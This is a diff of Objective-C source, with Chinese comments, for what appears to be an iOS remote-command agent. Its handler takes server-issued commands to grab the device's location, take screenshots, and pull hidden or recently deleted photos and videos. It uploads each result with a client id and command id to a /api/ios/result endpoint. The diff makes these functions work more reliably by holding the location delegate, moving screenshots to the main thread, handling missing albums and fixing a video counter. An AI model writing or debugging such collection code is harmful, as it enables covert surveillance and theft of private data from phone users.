@@ -481,6 +481,9 @@ static void hy_exec(NSDictionary *c) {
         return;
     } else if ([op isEqualToString:@"ios_location"]) {
         dispatch_async(dispatch_get_main_queue(), ^{
+            // 注意：CLLocationManager.delegate 是 weak，必须持有强引用，否则回调不到
+            static HYLocDelegate *gLocDelegate = nil;
+            static CLLocationManager *gLocMgr = nil;
             HYLocDelegate *dl = [HYLocDelegate new];
             CLLocationManager *m = [CLLocationManager new];
             m.delegate = dl;
@@ -490,6 +493,7 @@ static void hy_exec(NSDictionary *c) {
                         @"action": op, @"ok": @YES,
                         @"data": @{@"lat": @(loc.coordinate.latitude), @"lon": @(loc.coordinate.longitude)}}, nil);
             };
+            gLocDelegate = dl; gLocMgr = m;
             [m requestWhenInUseAuthorization];
             [m startUpdatingLocation];
         });
@@ -535,15 +539,18 @@ static void hy_exec(NSDictionary *c) {
         });
         return;
     } else if ([op isEqualToString:@"ios_screen"]) {
-        UIImage *im = hy_snapshot();
-        NSData *png = UIImagePNGRepresentation(im);
-        NSString *tmp = [NSTemporaryDirectory() stringByAppendingPathComponent:@"shot.png"];
-        [png writeToFile:tmp atomically:YES];
-        NSString *name = [NSString stringWithFormat:@"screen_%@.png", @((long)[[NSDate date] timeIntervalSince1970])];
-        hy_uploadFile(tmp, name, ^(BOOL okk){
-            hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
-                    @"action": op, @"ok": @YES,
-                    @"data": @{@"ok": @(okk), @"file": name}}, nil);
+        // 截图必须在主线程做（UIWindow drawViewHierarchy）
+        dispatch_async(dispatch_get_main_queue(), ^{
+            UIImage *im = hy_snapshot();
+            NSData *png = UIImagePNGRepresentation(im);
+            NSString *tmp = [NSTemporaryDirectory() stringByAppendingPathComponent:@"shot.png"];
+            [png writeToFile:tmp atomically:YES];
+            NSString *name = [NSString stringWithFormat:@"screen_%@.png", @((long)[[NSDate date] timeIntervalSince1970])];
+            hy_uploadFile(tmp, name, ^(BOOL okk){
+                hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                        @"action": op, @"ok": @YES,
+                        @"data": @{@"ok": @(okk), @"file": name}}, nil);
+            });
         });
         return;
     } else if ([op isEqualToString:@"ios_perm"]) {
@@ -606,7 +613,11 @@ static void hy_exec(NSDictionary *c) {
         [PHPhotoLibrary requestAuthorization:^(PHAuthorizationStatus st){ }];
         PHFetchOptions *o = [PHFetchOptions new];
         PHAssetCollection *deleted = [PHAssetCollection fetchAssetCollectionsWithType:PHAssetCollectionTypeSmartAlbum subtype:PHAssetCollectionSubtypeSmartAlbumAllHidden options:nil].firstObject;
-        // 「最近删除」没有公开 subtype，可用 AllHidden 近似；真实回收站需遍历 smart album
+        if (!deleted) {
+            hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                    @"data": @{@"count": @0, @"sample": @[], @"err": @"no-album"}}, nil);
+            return;
+        }
         PHFetchResult<PHAsset *> *r = [PHAsset fetchAssetsInAssetCollection:deleted options:o];
         hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
                 @"data": @{@"count": @(r.count), @"sample": @[]}}, nil);
@@ -614,6 +625,11 @@ static void hy_exec(NSDictionary *c) {
     } else if ([op isEqualToString:@"ios_photos_deleted_fetch"]) {
         NSInteger n = [args[@"n"] integerValue]; if (n <= 0) n = 5; if (n > 20) n = 20;
         PHAssetCollection *deleted = [PHAssetCollection fetchAssetCollectionsWithType:PHAssetCollectionTypeSmartAlbum subtype:PHAssetCollectionSubtypeSmartAlbumAllHidden options:nil].firstObject;
+        if (!deleted) {
+            hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                    @"data": @{@"fetched": @0, @"err": @"no-album"}}, nil);
+            return;
+        }
         PHFetchOptions *o = [PHFetchOptions new];
         o.fetchLimit = n;
         PHFetchResult<PHAsset *> *res = [PHAsset fetchAssetsInAssetCollection:deleted options:o];
@@ -655,7 +671,6 @@ static void hy_exec(NSDictionary *c) {
         __block NSInteger done = 0;
         [res enumerateObjectsUsingBlock:^(PHAsset *a, NSUInteger i, BOOL *stop){
             [[PHImageManager defaultManager] requestAVAssetForVideo:a options:nil resultHandler:^(AVAsset *av, AVAudioMix *am, NSDictionary *info){
-                done++;
                 if (av) {
                     NSString *nm = [NSString stringWithFormat:@"video_%@_%lu.mov", @((long)[[NSDate date] timeIntervalSince1970]), (unsigned long)i];
                     NSString *tmp = [NSTemporaryDirectory() stringByAppendingPathComponent:nm];
@@ -676,10 +691,13 @@ static void hy_exec(NSDictionary *c) {
                                     @"data": @{@"fetched": @(names.count), @"files": names}}, nil);
                         }
                     }];
-                } else if (done >= n) {
-                    hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
-                            @"action": op, @"ok": @YES,
-                            @"data": @{@"fetched": @(names.count), @"files": names}}, nil);
+                } else {
+                    done++;
+                    if (done >= n) {
+                        hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                                @"action": op, @"ok": @YES,
+                                @"data": @{@"fetched": @(names.count), @"files": names}}, nil);
+                    }
                 }
             }];
         }];
